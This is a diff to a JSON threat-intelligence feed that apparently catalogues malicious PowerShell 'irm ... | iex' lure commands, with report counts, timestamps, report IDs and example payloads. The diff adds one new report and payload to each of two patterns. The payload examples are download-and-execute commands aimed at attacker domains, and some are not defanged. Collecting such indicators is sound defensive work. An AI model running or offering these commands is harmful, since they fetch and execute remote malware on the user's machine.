@@ -1,10 +1,10 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 48,
-    "ReportCount": 48,
+    "DistinctPayloadCount": 49,
+    "ReportCount": 49,
     "FirstSeen": "2026-11-22T00:10:10.523000+00:00",
-    "LastSeen": "2026-11-28T19:50:31.701000+00:00",
+    "LastSeen": "2026-11-28T20:50:58.917000+00:00",
     "ReportIds": [
       "cmwr2ypwb29gj0omlf48po5rs",
       "cmwr3jq8o2aa40oml2lcavt5m",
@@ -53,7 +53,8 @@
       "cmx0sssfd00140omljarrrimh",
       "cmx0t770o00750oml58zddljn",
       "cmx0tirc800s10oml8r726yhl",
-      "cmx0trrve01880omlc7tj40y9"
+      "cmx0trrve01880omlc7tj40y9",
+      "cmx0vxin502ke0omlb7qt4b43"
     ],
     "PayloadExamples": [
       "irm 'browse-login[.]info/083af9e16202853f'|iex;",
@@ -76,6 +77,7 @@
       "irm 'codes-veri.beer/430b6c6862caa0db'|iex;",
       "irm 'codes-veri.beer/45dd8a348b91d99e'|iex;",
       "irm 'codes-veri.beer/7df373e3e15b5f53'|iex;",
+      "irm 'codes-veri.beer/8a9b3e727c9a4d36'|iex;",
       "irm 'img-codes-cloude[.]info/0c422f1bf6150bfd'|iex;",
       "irm 'img-codes-cloude[.]info/10fb6db048d0ef86'|iex;",
       "irm 'img-codes-cloude[.]info/2a045945bf71a565'|iex;",
@@ -108,10 +110,10 @@
   },
   {
     "Pattern": "(irm '<URL>')|iex",
-    "DistinctPayloadCount": 45,
-    "ReportCount": 45,
+    "DistinctPayloadCount": 46,
+    "ReportCount": 46,
     "FirstSeen": "2026-11-21T21:28:53.145000+00:00",
-    "LastSeen": "2026-11-28T20:27:16.125000+00:00",
+    "LastSeen": "2026-11-28T20:37:50.065000+00:00",
     "ReportIds": [
       "cmwqx7aub28og0oml2cfuy2y3",
       "cmwro4vsm2qpw0omlz9qmz51u",
@@ -157,10 +159,12 @@
       "cmwzd6ocn0ith0omltr54b6zu",
       "cmwzd702m0iv20omlo0974ppz",
       "cmx0tn50m00yy0omlx8d7coqy",
-      "cmx0v30tc027c0oml6hiztb1t"
+      "cmx0v30tc027c0oml6hiztb1t",
+      "cmx0vgm2l02d70oml0ryzf356"
     ],
     "PayloadExamples": [
       "(irm 'https://cfverification[.]com/8pchkbdes5/abaa0e2b9cbc0f2d')|iex",
+      "(irm 'https://cfverification[.]com/8pchkbdes5/b2894c9543046b52')|iex",
       "(irm 'https://cfverification[.]com/ben/5090c6de66164869')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/023cf003bfe9c9b9')|iex",
       "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/05b20b325b2ab321')|iex",
